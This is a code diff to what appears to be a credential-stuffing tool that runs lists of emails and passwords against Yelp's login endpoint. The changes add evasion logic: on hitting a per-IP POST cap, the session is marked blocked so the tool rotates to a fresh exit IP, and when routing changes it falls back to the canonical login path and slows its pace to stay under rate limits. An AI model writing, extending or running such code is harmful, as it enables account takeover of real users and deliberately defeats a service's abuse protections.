@@ -469,7 +469,13 @@ const lanes = HOSTS.map((host, idx) => ({
 
   for (let i = 0; i < creds.length && !blocked; i++) {
     if (Date.now() - t0 > MAXT) { rec({ event: 'timecap', at: i }); break; }
-    if (posted >= budget) { rec({ event: 'budget', at: i, posted }); break; }
+    if (posted >= budget) {
+      rec({ event: 'budget', at: i, posted, path: postPath });
+      // Canonical fallback is capped at 30 POSTs per IP: end this session as blocked
+      // so run.js rotates to a fresh exit instead of reusing the capped one.
+      if (postPath === '/login/newajax') { abandonReason = 'canonical_budget'; blocked = true; }
+      break;
+    }
     const c = creds[i];
     let fin = false;
     let noiseReloaded = false;
@@ -578,6 +584,20 @@ const lanes = HOSTS.map((host, idx) => ({
           const h = await hydrate(lane, 3, false);
           if (h) { lane.csrf = await csrfOf(lane); await armWidget(lane); sinceReload = 0; reloads++; continue; }
           lane.dead = true;
+        }
+        // Persistent route-noise on the percent-encoded path means Yelp's routing
+        // layer changed and now sends every encoded POST to the magic-link handler.
+        // Fall back to the canonical path in-place and retry the same row; do NOT
+        // reject the session/exit as burned.
+        if (postPath !== '/login/newajax') {
+          rec({ event: 'path_fallback', at: i + 1, from: postPath, reason: 'route_noise' });
+          postPath = '/login/newajax';
+          paceRate = 14;
+          budget = Math.min(budget, 30);
+          noiseReloaded = false;
+          att = -1;
+          await sleep(300);
+          continue;
         }
         unresolved++;
         rec({ event: 'row_unresolved', at: i + 1, email: c.email, why: 'route' });
